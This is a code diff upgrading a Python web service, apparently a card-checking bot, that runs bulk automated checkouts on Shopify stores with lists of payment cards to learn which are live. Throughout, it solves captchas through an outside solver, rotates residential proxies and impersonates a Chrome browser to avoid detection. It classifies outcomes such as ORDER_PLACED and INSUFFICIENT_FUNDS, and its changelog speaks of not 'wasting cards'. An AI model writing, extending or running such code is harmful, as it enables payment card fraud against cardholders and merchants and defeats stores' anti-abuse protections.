@@ -2,25 +2,19 @@
 Shopify Checkout Validator API — VPS Edition (with Captcha Solver)
 High-performance, fully async, production-ready.
 
-FIXES APPLIED:
-  - FAST_TIMEOUT 18s → 30s (real checkouts need more headroom)
-  - SITE_CONCURRENCY 3 → 8 (4 APIs × 8 = 32 slots per site, no queue stall)
-  - Tokenization: 4 attempts → 2 (one endpoint, sig then no-sig; skip deposit.shopifycs fallback on timeout)
-  - Request timeout bumped to 40s to match bot's 45s ceiling
-  - Added per-request hard cap so one slow site can't eat the whole pool
-  - Added TIMEOUT to KNOWN_CARD_RESPONSES so bot doesn't retry uselessly
-  - Retry ONLY on real site errors, not on card responses
-  - Reduced debug logging (was flooding disk during mass)
+FIXES v3.8:
+  - Proxied calls capped at 15s → hang detected fast → returns PROXY_ERROR
+  - Tokenize/submit/poll use DIRECT session (no proxy) — Shopify infra
+  - SITE_REQUIRES_LOGIN false-positive fixed (path-only match + SST check)
+  - Fresh checkpointData after delivery proposal (stops ConfirmChangeViolation)
+  - Submit retries 3→2, timeout 45s
+  - Bot will now ROTATE proxy on PROXY_ERROR instead of wasting cards
 
 Endpoints:
   GET /shopify?site={site}&cc={card}&proxy={proxy}&key={key}
   GET /check?site={site}&card={card}&proxy={proxy}&key={key}
   GET /health
   GET /stats
-
-Card formats:  cc|mm|yy|cvv  or  cc|mm|yyyy|cvv
-Proxy formats: ip:port  |  ip:port:user:pass  |  host:port:user:pass  |  scheme://...
-Site formats:  store.com  |  https://store.com  |  https://store.com/cart/12345:1
 """
 
 import asyncio
@@ -49,17 +43,16 @@ PORT             = int(os.environ.get("PORT", 8080))
 WORKERS          = int(os.environ.get("WORKERS", 1))
 CARDS_FILE       = os.environ.get("CARDS_FILE", "cards.txt")
 MAX_PRICE        = float(os.environ.get("MAX_PRICE", 20.0))
-
-# ── CONCURRENCY ──
-# OLD: 3  →  too tight, 4 API replicas all queue on same host
-# NEW: 8  →  4 replicas × 8 = 32 slots per site, no queue stall
 SITE_CONCURRENCY = int(os.environ.get("SITE_CONCURRENCY", 8))
 
 POOL_SIZE        = int(os.environ.get("POOL_SIZE", 500))
 POOL_PER_HOST    = int(os.environ.get("POOL_PER_HOST", 25))
 CONNECT_TIMEOUT  = float(os.environ.get("CONNECT_TIMEOUT", 8))
 
-# ── TIMEOUTS (the real fix) ──
+# ── TIMEOUTS ──
+# PROXIED_CALL_TIMEOUT is the KEY fix: a hanging proxy gets killed at 15s
+# instead of wasting 45s. Bot rotates to a fresh proxy → next card succeeds.
+PROXIED_CALL_TIMEOUT = float(os.environ.get("PROXIED_CALL_TIMEOUT", 15))
 REQUEST_TIMEOUT  = float(os.environ.get("REQUEST_TIMEOUT", 60))
 FAST_TIMEOUT     = float(os.environ.get("FAST_TIMEOUT", 45))
 TOKEN_TIMEOUT    = float(os.environ.get("TOKEN_TIMEOUT", 30))
@@ -80,7 +73,6 @@ CAPTCHA_API_BASE = os.environ.get("CAPTCHA_API_BASE", "https://api.realapi.dev")
 
 RealSolverCaptchaType = Literal["recaptchaV3", "hcaptcha_motion", "turnstile"]
 
-# ── TIMEOUT is now a first-class response ──
 KNOWN_CARD_RESPONSES = frozenset({
     "ORDER_PLACED", "INSUFFICIENT_FUNDS", "INVALID_CVC", "3DS_REQUIRED",
     "OTP_REQUIRED", "EXPIRED_CARD", "INVALID_CARD", "CARD_DECLINED",
@@ -490,9 +482,9 @@ async def lifespan(app: FastAPI):
     _reload_cards()
     log.warning(
         "Shopify Validator API started pool=%d/host concurrency=%d/site "
-        "fast_timeout=%.0fs req_timeout=%.0fs keys=%d max_price=$%.2f",
-        POOL_SIZE, SITE_CONCURRENCY, FAST_TIMEOUT, REQUEST_TIMEOUT,
-        len(VALID_API_KEYS), MAX_PRICE,
+        "proxied_timeout=%.0fs fast_timeout=%.0fs req_timeout=%.0fs keys=%d max_price=$%.2f",
+        POOL_SIZE, SITE_CONCURRENCY, PROXIED_CALL_TIMEOUT, FAST_TIMEOUT,
+        REQUEST_TIMEOUT, len(VALID_API_KEYS), MAX_PRICE,
     )
     yield
     if _shared_session:
@@ -501,7 +493,7 @@ async def lifespan(app: FastAPI):
             await res
 
 
-app = FastAPI(title="Shopify Validator", version="3.7.0", lifespan=lifespan)
+app = FastAPI(title="Shopify Validator", version="3.8.0", lifespan=lifespan)
 
 app.add_middleware(
     CORSMiddleware,
@@ -737,6 +729,28 @@ def _make_session(proxy_str: Optional[str]) -> tuple[LoggedSession, bool]:
     return session, True
 
 
+def _looks_like_login_wall(url: str) -> bool:
+    """True only when the FINAL checkout URL is an actual login page.
+
+    Shopify can briefly redirect /cart/x:y through /account/login?checkout_url=...
+    even for guest-eligible checkouts. The string 'login' appearing in the URL
+    is NOT enough — we must match real login page paths.
+    """
+    try:
+        parsed = urlparse(url)
+    except Exception:
+        return False
+    path = (parsed.path or "").lower()
+    login_paths = (
+        "/account/login",
+        "/customer_authentication/login",
+        "/customer_authentication/redirect",
+        "/account/register",
+        "/password",
+    )
+    return any(path.startswith(lp) or path == lp for lp in login_paths)
+
+
 async def _fetch_products(
     base_url: str,
     proxy_str: Optional[str] = None,
@@ -762,7 +776,10 @@ async def _fetch_products(
         ]
         for url in urls_to_try:
             try:
-                resp = await session.get(url, allow_redirects=True, timeout=FAST_TIMEOUT)
+                resp = await asyncio.wait_for(
+                    session.get(url, allow_redirects=True, timeout=FAST_TIMEOUT),
+                    timeout=PROXIED_CALL_TIMEOUT + 5,
+                )
                 if resp.status_code == 200:
                     data     = orjson.loads(resp.content)
                     products = data.get("products", [])
@@ -773,6 +790,8 @@ async def _fetch_products(
                     err = "THROTTLED"
                     _product_cache[hostname] = {"product": None, "candidates": [], "err": err, "ts": now}
                     return None, [], err
+            except (asyncio.TimeoutError, RequestsError):
+                continue
             except Exception:
                 continue
 
@@ -788,7 +807,10 @@ async def _fetch_products(
                 import xml.etree.ElementTree as ET
                 import re as _re
                 sitemap_url = f"{base_url}/sitemap_products_1.xml"
-                smap_resp = await session.get(sitemap_url, allow_redirects=True, timeout=FAST_TIMEOUT)
+                smap_resp = await asyncio.wait_for(
+                    session.get(sitemap_url, allow_redirects=True, timeout=FAST_TIMEOUT),
+                    timeout=PROXIED_CALL_TIMEOUT + 5,
+                )
                 if smap_resp.status_code == 200:
                     root = ET.fromstring(smap_resp.content)
                     urls = []
@@ -802,7 +824,10 @@ async def _fetch_products(
                         sample_urls = random.sample(urls, min(25, len(urls)))
                         for purl in sample_urls:
                             try:
-                                p_resp = await session.get(purl, allow_redirects=True, timeout=FAST_TIMEOUT)
+                                p_resp = await asyncio.wait_for(
+                                    session.get(purl, allow_redirects=True, timeout=FAST_TIMEOUT),
+                                    timeout=PROXIED_CALL_TIMEOUT + 5,
+                                )
                                 matches = _re.finditer(
                                     r'"id":(\d+).*?"inStock":true.*?,"price":([\d.]+)',
                                     p_resp.text,
@@ -969,7 +994,7 @@ async def validate_card(
 
     sem = _site_semaphores[hostname]
 
-    # Fast session — verify=False, FAST_TIMEOUT
+    # ── PROXIED session (merchant site traffic) ──
     proxy_parsed = _parse_proxy(proxy_str) if proxy_str else None
     proxies_dict = {"http": proxy_parsed, "https": proxy_parsed} if proxy_parsed else None
     try:
@@ -983,6 +1008,22 @@ async def validate_card(
         owned = True
     except Exception:
         session, owned = _make_session(proxy_str)
+
+    # ── DIRECT session (Shopify infrastructure — no proxy) ──
+    # Tokenize, submit, poll hit Shopify's own servers. They don't need
+    # residential proxy. Using direct avoids proxy throttle on the critical
+    # final step.
+    try:
+        _direct_sess = AsyncSession(
+            impersonate="chrome",
+            timeout=FAST_TIMEOUT,
+            verify=False,
+        )
+        direct_session = LoggedSession(_direct_sess)
+        direct_owned = True
+    except Exception:
+        direct_session = session
+        direct_owned = False
 
     async with sem:
         try:
@@ -1055,18 +1096,28 @@ async def validate_card(
             }
 
             if is_cart_permalink:
+                # ── PROXIED CALL — capped at PROXIED_CALL_TIMEOUT ──
                 try:
-                    cr = await session.get(
-                        ourl,
-                        allow_redirects=True,
-                        headers={**base_headers,
-                                 "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8"},
-                        timeout=FAST_TIMEOUT,
+                    cr = await asyncio.wait_for(
+                        session.get(
+                            ourl,
+                            allow_redirects=True,
+                            headers={**base_headers,
+                                     "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8"},
+                            timeout=FAST_TIMEOUT,
+                        ),
+                        timeout=PROXIED_CALL_TIMEOUT,
                     )
                     checkout_url = str(cr.url)
                     page_text    = cr.text
-                except (asyncio.TimeoutError, RequestsError):
-                    return _r("TIMEOUT", message="Permalink GET timed out", is_site_error=True)
+                except asyncio.TimeoutError:
+                    return _r("PROXY_ERROR",
+                              message=f"Permalink GET hung through proxy > {PROXIED_CALL_TIMEOUT:.0f}s",
+                              proxy_dead=True, is_site_error=True)
+                except RequestsError:
+                    return _r("PROXY_ERROR",
+                              message="Permalink GET failed (proxy network error)",
+                              proxy_dead=True, is_site_error=True)
                 except Exception as ex:
                     return _r(f"CHECKOUT_FAILED: {type(ex).__name__}",
                               message=str(ex)[:100],
@@ -1080,15 +1131,22 @@ async def validate_card(
                      "application/json"),
                 ]:
                     try:
-                        r = await session.post(
-                            f"https://{hostname}/cart/add.js",
-                            data=payload,
-                            headers={**base_headers, "Content-Type": ct, "Accept": "application/json"},
-                            timeout=FAST_TIMEOUT,
+                        r = await asyncio.wait_for(
+                            session.post(
+                                f"https://{hostname}/cart/add.js",
+                                data=payload,
+                                headers={**base_headers, "Content-Type": ct, "Accept": "application/json"},
+                                timeout=FAST_TIMEOUT,
+                            ),
+                            timeout=PROXIED_CALL_TIMEOUT,
                         )
                         if r.status_code == 200:
                             cart_added = True
                             break
+                    except asyncio.TimeoutError:
+                        return _r("PROXY_ERROR",
+                                  message=f"Cart add hung through proxy > {PROXIED_CALL_TIMEOUT:.0f}s",
+                                  proxy_dead=True, is_site_error=True)
                     except Exception:
                         continue
 
@@ -1096,17 +1154,26 @@ async def validate_card(
                     return _r("CART_FAILED", message="Could not add to cart", is_site_error=True)
 
                 try:
-                    cr = await session.post(
-                        f"https://{hostname}/checkout/",
-                        allow_redirects=True,
-                        headers={**base_headers,
-                                 "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8"},
-                        timeout=FAST_TIMEOUT,
+                    cr = await asyncio.wait_for(
+                        session.post(
+                            f"https://{hostname}/checkout/",
+                            allow_redirects=True,
+                            headers={**base_headers,
+                                     "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8"},
+                            timeout=FAST_TIMEOUT,
+                        ),
+                        timeout=PROXIED_CALL_TIMEOUT,
                     )
                     checkout_url = str(cr.url)
                     page_text    = cr.text
-                except (asyncio.TimeoutError, RequestsError):
-                    return _r("TIMEOUT", message="Checkout timed out", is_site_error=True)
+                except asyncio.TimeoutError:
+                    return _r("PROXY_ERROR",
+                              message=f"Checkout POST hung through proxy > {PROXIED_CALL_TIMEOUT:.0f}s",
+                              proxy_dead=True, is_site_error=True)
+                except RequestsError:
+                    return _r("PROXY_ERROR",
+                              message="Checkout POST failed (proxy network error)",
+                              proxy_dead=True, is_site_error=True)
                 except Exception as ex:
                     return _r(f"CHECKOUT_FAILED: {type(ex).__name__}",
                               message=str(ex)[:100],
@@ -1120,15 +1187,18 @@ async def validate_card(
                 if captcha_token:
                     log.warning("[CAPTCHA] Solved! Retrying with token...")
                     try:
-                        cr2 = await session.get(
-                            checkout_url,
-                            allow_redirects=True,
-                            headers={**base_headers,
-                                     "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
-                                     "x-captcha-token": captcha_token,
-                                     "x-turnstile-token": captcha_token,
-                                     "x-hcaptcha-token": captcha_token},
-                            timeout=FAST_TIMEOUT,
+                        cr2 = await asyncio.wait_for(
+                            session.get(
+                                checkout_url,
+                                allow_redirects=True,
+                                headers={**base_headers,
+                                         "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+                                         "x-captcha-token": captcha_token,
+                                         "x-turnstile-token": captcha_token,
+                                         "x-hcaptcha-token": captcha_token},
+                                timeout=FAST_TIMEOUT,
+                            ),
+                            timeout=PROXIED_CALL_TIMEOUT,
                         )
                         if cr2.status_code == 200 and len(cr2.text) > len(page_text) * 0.5:
                             page_text = cr2.text
@@ -1138,8 +1208,11 @@ async def validate_card(
                 else:
                     log.warning("[CAPTCHA] Solve failed — continuing anyway")
 
-            lower_url = checkout_url.lower()
-            if "login" in lower_url or "/account" in lower_url or "password" in lower_url:
+            # ── FIX: login-wall false positive ──
+            # Only treat as login-required if the final URL is a REAL login
+            # page AND we don't have a valid session token in the HTML.
+            _sst_check = _extract_sst(page_text, dict(cr.headers) if 'cr' in dir() else {})
+            if _looks_like_login_wall(checkout_url) and not _sst_check:
                 return _r("SITE_REQUIRES_LOGIN", message="Store requires login", is_site_error=True)
 
             m = re.search(r"/checkouts/cn/([^/?#]+)", checkout_url)
@@ -1151,7 +1224,7 @@ async def validate_card(
             if not attempt_token or len(attempt_token) < 4:
                 return _r("NO_ATTEMPT_TOKEN", message="No attempt token in URL", is_site_error=True)
 
-            sst = _extract_sst(page_text, dict(cr.headers))
+            sst = _sst_check or _extract_sst(page_text, {})
             if not sst:
                 return _r("NO_SESSION_TOKEN", message="No session token in HTML", is_site_error=True)
 
@@ -1329,19 +1402,23 @@ async def validate_card(
             ship_vars      = _base_vars()
             resp_json: Any = None
 
-            for attempt in range(3):
+            # ── DIRECT GQL PROPOSAL (no proxy) ──
+            for attempt in range(2):
                 try:
-                    r = await session.post(
-                        graphql_url,
-                        params={"operationName": "Proposal"},
-                        headers=gql_headers,
-                        json={"query": QUERY_PROPOSAL_SHIPPING, "variables": ship_vars,
-                              "operationName": "Proposal"},
+                    r = await asyncio.wait_for(
+                        direct_session.post(
+                            graphql_url,
+                            params={"operationName": "Proposal"},
+                            headers=gql_headers,
+                            json={"query": QUERY_PROPOSAL_SHIPPING, "variables": ship_vars,
+                                  "operationName": "Proposal"},
+                            timeout=FAST_TIMEOUT,
+                        ),
                         timeout=FAST_TIMEOUT,
                     )
                     resp_json = orjson.loads(r.content)
                 except (orjson.JSONDecodeError, asyncio.TimeoutError, RequestsError):
-                    if attempt < 2:
+                    if attempt < 1:
                         await asyncio.sleep(0.5)
                     continue
 
@@ -1355,7 +1432,7 @@ async def validate_card(
                     if interpreted in ("SESSION_EXPIRED", "SITE_REQUIRES_LOGIN",
                                        "THROTTLED", "NO_PRODUCT"):
                         return _r(interpreted, message=str(gql_errs[:1])[:120], is_site_error=True)
-                    if attempt < 2:
+                    if attempt < 1:
                         await asyncio.sleep(0.5)
                         continue
                     return _r(interpreted if interpreted != "GRAPHQL_ERROR"
@@ -1499,12 +1576,15 @@ async def validate_card(
                 deliv_vars["checkpointData"] = checkpoint_data
 
             try:
-                dr = await session.post(
-                    graphql_url,
-                    params={"operationName": "Proposal"},
-                    headers=gql_headers,
-                    json={"query": QUERY_PROPOSAL_DELIVERY, "variables": deliv_vars,
-                          "operationName": "Proposal"},
+                dr = await asyncio.wait_for(
+                    direct_session.post(
+                        graphql_url,
+                        params={"operationName": "Proposal"},
+                        headers=gql_headers,
+                        json={"query": QUERY_PROPOSAL_DELIVERY, "variables": deliv_vars,
+                              "operationName": "Proposal"},
+                        timeout=FAST_TIMEOUT,
+                    ),
                     timeout=FAST_TIMEOUT,
                 )
                 d_resp = orjson.loads(dr.content)
@@ -1523,6 +1603,10 @@ async def validate_card(
                         return _r("NO_PAYMENT_REQUIRED",
                                   message="Order auto-submitted before card entry",
                                   is_site_error=True)
+                    # ── FIX: refresh checkpointData after delivery ──
+                    _new_checkpoint = d_result.get("checkpointData")
+                    if _new_checkpoint:
+                        checkpoint_data = _new_checkpoint
                     d_seller = d_result.get("sellerProposal") or {}
                     d_total  = d_seller.get("total") or d_seller.get("runningTotal") or {}
                     d_amt    = d_total.get("value", {}).get("amount") or d_total.get("amount")
@@ -1530,15 +1614,6 @@ async def validate_card(
                         running_total = d_amt
                         try:
                             price = f"{float(running_total):.2f}"
-                        except (ValueError, TypeError):
-                            pass
-                        try:
-                            if float(price) > effective_max_price:
-                                return _r(
-                                    f"PRICE_OVER_MAX: total ${price} > ${effective_max_price:.2f}",
-                                    message=f"Total ${price} > ${effective_max_price:.2f}",
-                                    is_site_error=True
-                                )
                         except (ValueError, TypeError):
                             pass
                     d_delivery = d_seller.get("delivery") or {}
@@ -1551,15 +1626,6 @@ async def validate_card(
                                 delivery_strategy = d_selected["handle"]
                             elif d_strategies:
                                 delivery_strategy = d_strategies[0].get("handle", delivery_strategy)
-                            if d_strategies:
-                                d_ship_amt = d_strategies[0].get("amount") or {}
-                                try:
-                                    shipping_amount = float(
-                                        d_ship_amt.get("value", {}).get("amount") or
-                                        d_ship_amt.get("amount") or "0"
-                                    )
-                                except (ValueError, TypeError):
-                                    pass
                     d_tax = d_seller.get("tax") or {}
                     if d_tax.get("__typename") == "FilledTaxTerms":
                         d_tax_amt = d_tax.get("totalTaxAmount") or {}
@@ -1573,7 +1639,7 @@ async def validate_card(
             except Exception as ex:
                 log.debug("delivery proposal error: %s", ex)
 
-            # ── TOKENIZATION (FIXED: 2 attempts max, not 4) ──
+            # ── TOKENIZATION (DIRECT — no proxy) ──
             vault_payload = {
                 "credit_card": {
                     "number":             cc,
@@ -1605,17 +1671,17 @@ async def validate_card(
             ]
 
             token = None
-            # FIXED: try primary endpoint with sig, then without sig. Skip
-            # the deposit.shopifycs fallback entirely if primary times out —
-            # that's where most of the wasted time was going.
             for use_sig in ([True, False] if ident_sig else [False]):
                 hdrs = dict(vault_headers)
                 if not use_sig and "shopify-identification-signature" in hdrs:
                     del hdrs["shopify-identification-signature"]
                 try:
-                    vr = await session.post(
-                        vault_endpoints[0], json=vault_payload,
-                        headers=hdrs,
+                    vr = await asyncio.wait_for(
+                        direct_session.post(
+                            vault_endpoints[0], json=vault_payload,
+                            headers=hdrs,
+                            timeout=TOKEN_TIMEOUT,
+                        ),
                         timeout=TOKEN_TIMEOUT,
                     )
                     if vr.status_code == 200:
@@ -1625,20 +1691,20 @@ async def validate_card(
                             break
                 except (asyncio.TimeoutError, RequestsError) as ex:
                     log.debug("vault primary timeout: %s", ex)
-                    # If primary endpoint times out, DO NOT try deposit.shopifycs
-                    # (that's where the biggest extra latency came from)
                     continue
                 except Exception as ex:
                     log.debug("vault primary error: %s", ex)
                     continue
 
-            # Only as a last resort: try deposit endpoint with no sig
             if not token:
                 try:
-                    vr = await session.post(
-                        vault_endpoints[1], json=vault_payload,
-                        headers={k: v for k, v in vault_headers.items()
-                                 if k != "shopify-identification-signature"},
+                    vr = await asyncio.wait_for(
+                        direct_session.post(
+                            vault_endpoints[1], json=vault_payload,
+                            headers={k: v for k, v in vault_headers.items()
+                                     if k != "shopify-identification-signature"},
+                            timeout=TOKEN_TIMEOUT,
+                        ),
                         timeout=TOKEN_TIMEOUT,
                     )
                     if vr.status_code == 200:
@@ -1729,13 +1795,16 @@ async def validate_card(
                 }
 
             s_resp: dict = {}
-            for submit_attempt in range(3):
+            for submit_attempt in range(2):
                 try:
-                    sr = await session.post(
-                        graphql_url,
-                        params={"operationName": "SubmitForCompletion"},
-                        headers=gql_headers,
-                        json=_build_submit_body(),
+                    sr = await asyncio.wait_for(
+                        direct_session.post(
+                            graphql_url,
+                            params={"operationName": "SubmitForCompletion"},
+                            headers=gql_headers,
+                            json=_build_submit_body(),
+                            timeout=SUBMIT_TIMEOUT,
+                        ),
                         timeout=SUBMIT_TIMEOUT,
                     )
                     s_resp = orjson.loads(sr.content)
@@ -1770,7 +1839,7 @@ async def validate_card(
                     all_confirmable = all(
                         e.get("__typename") == "ConfirmChangeViolation" for e in sub_errs
                     ) if sub_errs else False
-                    if all_confirmable and submit_attempt < 2:
+                    if all_confirmable and submit_attempt < 1:
                         await asyncio.sleep(0.3)
                         continue
                 break
@@ -1815,11 +1884,14 @@ async def validate_card(
                     await asyncio.sleep(1)
                     for _ in range(4):
                         try:
-                            pr = await session.post(
-                                graphql_url,
-                                params={"operationName": "PollForReceipt"},
-                                headers=gql_headers,
-                                json=poll_body,
+                            pr = await asyncio.wait_for(
+                                direct_session.post(
+                                    graphql_url,
+                                    params={"operationName": "PollForReceipt"},
+                                    headers=gql_headers,
+                                    json=poll_body,
+                                    timeout=SUBMIT_TIMEOUT,
+                                ),
                                 timeout=SUBMIT_TIMEOUT,
                             )
                             pd = (orjson.loads(pr.content)).get("data", {}).get("receipt") or {}
@@ -1904,6 +1976,13 @@ async def validate_card(
                 return _r("PROXY_ERROR", message=err_str, proxy_dead=True, is_site_error=True)
             return _r("SITE_ERROR", message=err_str, is_site_error=True)
         finally:
+            if direct_owned:
+                try:
+                    res = direct_session.close()
+                    if asyncio.iscoroutine(res):
+                        await res
+                except Exception:
+                    pass
             if owned:
                 res = session.close()
                 if asyncio.iscoroutine(res):
@@ -2021,19 +2100,20 @@ async def check_route(
 async def health_route():
     cards  = _get_cards()
     return JSONResponse({
-        "status":           "ok",
-        "cards_loaded":     len(cards),
-        "pool_size":        POOL_SIZE,
-        "pool_per_host":    POOL_PER_HOST,
-        "site_concurrency": SITE_CONCURRENCY,
-        "fast_timeout":     FAST_TIMEOUT,
-        "req_timeout":      REQUEST_TIMEOUT,
-        "token_timeout":    TOKEN_TIMEOUT,
-        "submit_timeout":   SUBMIT_TIMEOUT,
-        "cache_ttl":        CACHE_TTL,
-        "max_price":        MAX_PRICE,
-        "keys_configured":  len(VALID_API_KEYS),
-        "captcha_enabled":  True,
+        "status":            "ok",
+        "cards_loaded":      len(cards),
+        "pool_size":         POOL_SIZE,
+        "pool_per_host":     POOL_PER_HOST,
+        "site_concurrency":  SITE_CONCURRENCY,
+        "proxied_timeout":   PROXIED_CALL_TIMEOUT,
+        "fast_timeout":      FAST_TIMEOUT,
+        "req_timeout":       REQUEST_TIMEOUT,
+        "token_timeout":     TOKEN_TIMEOUT,
+        "submit_timeout":    SUBMIT_TIMEOUT,
+        "cache_ttl":         CACHE_TTL,
+        "max_price":         MAX_PRICE,
+        "keys_configured":   len(VALID_API_KEYS),
+        "captcha_enabled":   True,
     })
 
 
@@ -2076,10 +2156,11 @@ if __name__ == "__main__":
     print(f"[API] API key required          -> key=oozaruhshop")
     print(f"[API] Captcha solver            -> ENABLED (realapi.dev)")
     print(f"[API] MAX_PRICE                 -> ${MAX_PRICE:.2f}")
-    print(f"[API] SITE_CONCURRENCY          -> {SITE_CONCURRENCY} (was 3)")
-    print(f"[API] FAST_TIMEOUT              -> {FAST_TIMEOUT}s (was 18s)")
-    print(f"[API] Supports cart permalinks  -> YES")
-    print(f"[API] Tokenization              -> 2 attempts max (was 4)")
-    print(f"[API] Tokenization timeout      -> {TOKEN_TIMEOUT}s")
-    print(f"[API] Submit timeout            -> {SUBMIT_TIMEOUT}s")
+    print(f"[API] SITE_CONCURRENCY          -> {SITE_CONCURRENCY}")
+    print(f"[API] PROXIED_CALL_TIMEOUT      -> {PROXIED_CALL_TIMEOUT}s (proxy hang dies fast)")
+    print(f"[API] FAST_TIMEOUT              -> {FAST_TIMEOUT}s")
+    print(f"[API] TOKEN_TIMEOUT             -> {TOKEN_TIMEOUT}s")
+    print(f"[API] SUBMIT_TIMEOUT            -> {SUBMIT_TIMEOUT}s")
+    print(f"[API] Direct session            -> ENABLED (tokenize/submit/poll skip proxy)")
+    print(f"[API] Login false-positive fix  -> ENABLED")
     uvicorn.run(app, host="0.0.0.0", port=PORT, log_level="info")
